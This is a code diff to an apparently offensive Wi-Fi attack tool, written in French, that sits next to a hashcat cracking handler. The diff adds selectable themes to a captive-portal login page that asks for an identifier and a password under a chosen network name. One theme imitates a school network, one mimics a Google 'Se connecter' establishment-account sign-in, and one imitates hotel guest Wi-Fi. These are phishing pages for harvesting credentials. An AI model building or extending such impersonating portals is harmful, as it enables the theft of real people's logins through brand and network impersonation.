@@ -268,10 +268,14 @@ const handlers = {
     child.on("close", () => post({ kind: "result", text: "hashcat terminé" }));
   },
 
-  async portal(port) {
-    const p = Number(port) || PORTAL_PORT || 8080;
+  async portal(argLine) {
+    const parts = String(argLine || "").split("|");
+    const p = Number(parts[0]) || PORTAL_PORT || 8080;
+    const ssid = (parts[1] || arg("ssid", "Wi-Fi")).slice(0, 60);
+    const theme = parts[2] || "school";
+    portalCfg = { ssid, theme };
     startPortal(p);
-    await post({ kind: "result", text: "portail captif sur :" + p });
+    await post({ kind: "result", text: "portail captif « " + ssid + " » (" + theme + ") sur :" + p });
   },
 
   async stop() {
@@ -282,32 +286,44 @@ const handlers = {
 
 /* --------------------------------------------------------------- portal --- */
 let portalServer = null;
+let portalCfg = { ssid: "Wi-Fi", theme: "school" };
 
-const PORTAL_HTML = (ssid) => `<!doctype html><html lang="fr"><head>
+const PORTAL_THEMES = {
+  school: { accent: "#2563eb", bg: "linear-gradient(160deg,#0b1220,#111827 60%,#0b1220)", title: "Connexion au réseau", sub: "portail d'authentification", mark: "\u{1F3EB}" },
+  google: { accent: "#1a73e8", bg: "linear-gradient(160deg,#0b1220,#0f1b2d 60%,#0b1220)", title: "Se connecter", sub: "Compte \u00e9tablissement", mark: "G" },
+  hotel: { accent: "#d97706", bg: "linear-gradient(160deg,#12100b,#1c1810 60%,#12100b)", title: "Acc\u00e8s Wi-Fi", sub: "Wi-Fi invit\u00e9", mark: "\u{1F6CE}" }
+};
+
+function renderPortal(cfg) {
+  const t = PORTAL_THEMES[cfg.theme] || PORTAL_THEMES.school;
+  return `<!doctype html><html lang="fr"><head>
 <meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Connexion — ${ssid}</title>
+<title>Connexion — ${cfg.ssid}</title>
 <style>
   *{box-sizing:border-box}
   body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;
-    background:linear-gradient(160deg,#0b1220,#111827 60%,#0b1220);color:#e8eefc;
+    background:${t.bg};color:#e8eefc;
     font:15px/1.5 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;padding:20px}
   .card{width:100%;max-width:380px;background:#0f172a;border:1px solid #1f2b45;border-radius:18px;
     padding:26px;box-shadow:0 24px 60px rgba(0,0,0,.5)}
+  .mark{width:38px;height:38px;border-radius:10px;display:flex;align-items:center;justify-content:center;
+    background:${t.accent};color:#fff;font-weight:800;font-size:17px;margin-bottom:14px}
   h1{font-size:17px;margin:0 0 4px}
   p.sub{margin:0 0 20px;color:#8ba0c4;font-size:13px}
   label{display:block;font-size:12px;color:#8ba0c4;margin:14px 0 6px}
   input{width:100%;padding:11px 12px;border-radius:10px;border:1px solid #24314d;
     background:#0b1220;color:#e8eefc;font-size:14px;outline:none}
-  input:focus{border-color:#3b82f6}
+  input:focus{border-color:${t.accent}}
   button{width:100%;margin-top:20px;padding:12px;border:0;border-radius:10px;
-    background:#2563eb;color:#fff;font-size:14px;font-weight:600;cursor:pointer}
+    background:${t.accent};color:#fff;font-size:14px;font-weight:600;cursor:pointer}
   button:disabled{opacity:.6}
   .msg{margin-top:14px;font-size:12px;color:#f87171;min-height:16px}
   .ok{color:#34d399}
 </style></head><body>
 <div class="card">
-  <h1>Connexion au réseau</h1>
-  <p class="sub">${ssid} · portail d'authentification</p>
+  <div class="mark">${t.mark}</div>
+  <h1>${t.title}</h1>
+  <p class="sub">${cfg.ssid} · ${t.sub}</p>
   <form id="f">
     <label for="u">Identifiant</label>
     <input id="u" name="u" autocomplete="username" required>
@@ -336,6 +352,9 @@ document.getElementById("f").addEventListener("submit", async function (e) {
   }
 });
 </script></body></html>`;
+}
+
+const PORTAL_HTML = (ssid) => renderPortal({ ssid, theme: "school" });
 
 function startPortal(port) {
   if (portalServer) return;
@@ -360,7 +379,7 @@ function startPortal(port) {
       return res.end();
     }
     res.writeHead(200, { "content-type": "text/html; charset=utf-8" });
-    res.end(PORTAL_HTML(arg("ssid", "Wi-Fi")));
+    res.end(renderPortal(portalCfg));
   });
   portalServer.listen(port, () => console.log("[portal] écoute sur :" + port));
 }
